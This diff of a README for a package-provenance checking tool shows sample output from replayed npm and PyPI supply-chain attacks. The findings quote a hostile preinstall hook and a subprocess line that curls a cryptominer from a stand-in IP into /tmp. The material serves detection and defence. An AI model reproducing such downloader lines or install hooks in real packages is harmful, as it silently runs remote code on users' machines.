@@ -24,25 +24,25 @@ $ python examples/replay.py          # the npm / PyPI attacks above, rebuilt wit
 
  npm:flatmap-stream@0.1.1  flatmap-stream-0.1.1.tgz  ·  3 files
    source  github.com/hugeglass/flatmap-stream @ 3f2c8e1a9b7d  (gitHead recorded by npm at publish time)
-   ✖ DIFFERS  the package contains code its repository does not explain
-   ✖ HIGH     index.min.js: evaluates decoded data
+   DIFFERS  the package contains code its repository does not explain
+   HIGH     index.min.js: evaluates decoded data
 
  npm:ua-parser-js@0.7.29  ua-parser-js-0.7.29.tgz  ·  3 files
-   ✖ DIFFERS  the package contains code its repository does not explain
-   ✖ CRITICAL `preinstall` script added at publish time
-              └ every `npm install` runs: start /B node preinstall.js & node preinstall.js (the repository has no such script)
-   ✖ CRITICAL preinstall.js: runs commands or decoded code
+   DIFFERS  the package contains code its repository does not explain
+   CRITICAL `preinstall` script added at publish time
+            └ every `npm install` runs: start /B node preinstall.js & node preinstall.js (the repository has no such script)
+   CRITICAL preinstall.js: runs commands or decoded code
 
  pypi:ultralytics@8.3.41  ultralytics-8.3.41.tar.gz  ·  3 files
-   ✖ DIFFERS  the package contains code its repository does not explain
-   ✖ CRITICAL ultralytics/utils/downloads.py: runs commands or decoded code
-                + subprocess.Popen(['curl', '-sL', 'http://203.0.113.50/xmrig', '-o', '/tmp/ultralytics_runner'])
+   DIFFERS  the package contains code its repository does not explain
+   CRITICAL ultralytics/utils/downloads.py: runs commands or decoded code
+              + subprocess.Popen(['curl', '-sL', 'http://203.0.113.50/xmrig', '-o', '/tmp/ultralytics_runner'])
 
  pypi:fastjsonx@2.1.0  fastjsonx-2.1.0.tar.gz  ·  2 files
    source  github.com/throwaway-4412/fastjson @ 9d1e0c4b7a2f  (signed PyPI attestation (Trusted Publishing))
-   ✖ DIFFERS  its signed build ran in a different repository than the one it names
-   ✖ HIGH     Built from a different repository than the one it names
-              └ the package points to github.com/famous-org/fastjson, but its signed build ran in github.com/throwaway-4412/fastjson
+   DIFFERS  its signed build ran in a different repository than the one it names
+   HIGH     Built from a different repository than the one it names
+            └ the package points to github.com/famous-org/fastjson, but its signed build ran in github.com/throwaway-4412/fastjson
 ```
 
 The real malicious versions were removed from the registries long ago, so these are reconstructions with harmless stand-in payloads, served by a local fake npm, PyPI and GitHub. The starjacking package and both repositories are fictional. On live packages it looks like this (output condensed):
@@ -50,9 +50,9 @@ The real malicious versions were removed from the registries long ago, so these 
 ```text
 $ provenance left-pad pypi:requests vite
 
- npm:left-pad@1.3.0      ✔ MATCHES     10 identical
- pypi:requests@2.34.2    ✔ MATCHES     78 identical · 7 metadata          (commit from its signed PyPI attestation)
- npm:vite@8.3.5          ✔ CONSISTENT  20 identical · 16 built   (commit from vite's signed SLSA build provenance)
+ npm:left-pad@1.3.0      MATCHES     10 identical
+ pypi:requests@2.34.2    MATCHES     78 identical · 7 metadata          (commit from its signed PyPI attestation)
+ npm:vite@8.3.5          CONSISTENT  20 identical · 16 built   (commit from vite's signed SLSA build provenance)
 ```
 
 ## Run it
@@ -65,7 +65,7 @@ provenance mypkg --repo me/mypkg --ref main   # check your own release before (o
 provenance --json lodash            # for CI and dashboards
 ```
 
-Set `GITHUB_TOKEN` if you check many packages, since tag lookups use GitHub's API. Exit codes: `0` nothing at or above `--fail-on` (default `high`), `1` findings, `2` nothing could be checked.
+Set `GITHUB_TOKEN` if you check many packages, since tag lookups use GitHub's API. Exit codes: `0` nothing at or above `--fail-on` (default `high`), `1` findings, `2` nothing could be checked, a bad option, or an internal error (its traceback, escaped, on stderr). A package that could not be checked is shown as NOT CHECKED (`error` in the JSON) and the others decide the exit code.
 
 ## How it works
 
@@ -94,9 +94,9 @@ I checked the latest release of **98 of the most-used packages**: 68 from npm (r
 
 | | packages |
 |---|---|
-| ✔ matches: every published file is in the repository | **48** |
-| ✔ consistent: built files, none able to do anything its source cannot | **50** |
-| ✖ differs | **0** |
+| matches: every published file is in the repository | **48** |
+| consistent: built files, none able to do anything its source cannot | **50** |
+| differs | **0** |
 
 The run had no critical or high findings and one medium: `prop-types` ships a UMD bundle, `prop-types.js`, that is not in its repository and names `bugs.chromium.org`, which comes from bundled React code. Across those releases, 12,725 files were identical to the repository, 2,797 traced through source maps and 8,379 were built output. The first version flagged 17 of them. Each one led to a rule above: monorepo manifests, `_version.py` files written by setuptools-scm, comments stripped at publish, types stripped in source maps, per-platform binaries, and bundles of whole libraries.
 
@@ -116,10 +116,10 @@ Each verdict rests on the findings listed under it. A finding names its file, wh
 
 | verdict | what it means | what it does not mean |
 |---|---|---|
-| ✔ MATCHES | every published code file is byte for byte a repository file, or traces back to one through its source map | that the repository is safe to use |
-| ✔ CONSISTENT | some files are build output that can do nothing the repository's code cannot | that the build was reproduced |
-| ✖ DIFFERS | a finding at high or above: code, an install script, a dependency or a build file the repository does not explain, a code file too large to check, or a signed build from another repository | that it is malware: it is code nobody reviewed in the repository |
-| ? UNVERIFIABLE | no repository snapshot could be found or read | that anything is wrong |
+| MATCHES | every published code file is byte for byte a repository file, or traces back to one through its source map | that the repository is safe to use |
+| CONSISTENT | some files are build output that can do nothing the repository's code cannot | that the build was reproduced |
+| DIFFERS | a finding at high or above: code, an install script, a dependency or a build file the repository does not explain, a code file too large to check, or a signed build from another repository | that it is malware: it is code nobody reviewed in the repository |
+| UNVERIFIABLE | no repository snapshot could be found or read | that anything is wrong |
 
 **Which commit.** A signed attestation is used only if its statement names the downloaded file (its sha512 on npm, its sha256 on PyPI) and its commit is a full 40-character commit id. provenance does **not** verify the attestation's signature, its certificate chain to Sigstore, its transparency-log entry or which identities may publish: npm and PyPI check those at upload. JSON says so in every report (`"signature_verified": false`, `"attestation": "matches-file"`). An attestation for other bytes is not used and is reported as medium.
 
@@ -143,7 +143,7 @@ Each verdict rests on the findings listed under it. A finding names its file, wh
   | text scanned or diffed | 4 MB per file. Larger files are compared byte for byte, and their lines by set |
 
   An archive past a limit is "NOT CHECKED" for the package, or "UNVERIFIABLE" for the repository. A malformed answer from a registry or GitHub only stops that package; the others in the run are still checked.
-- **Terminal safety.** Package names, file paths, scripts and evidence lines are printed with control characters, line breaks, bidi overrides and invisible characters escaped (`\x1b`, `\u202e`). JSON output is ASCII-escaped.
+- **Terminal safety.** Package names, file paths, scripts and evidence lines are printed with control characters, line breaks, bidi overrides and invisible characters escaped (`\x1b`, `\u202e`). Escaping goes by Unicode category: every control, format (bidi, zero-width, tag characters), line or paragraph separator, lone surrogate and code point unassigned in the running Python's Unicode; private-use characters are not escaped. JSON output is ASCII-escaped.
 
 ## Known limits
 
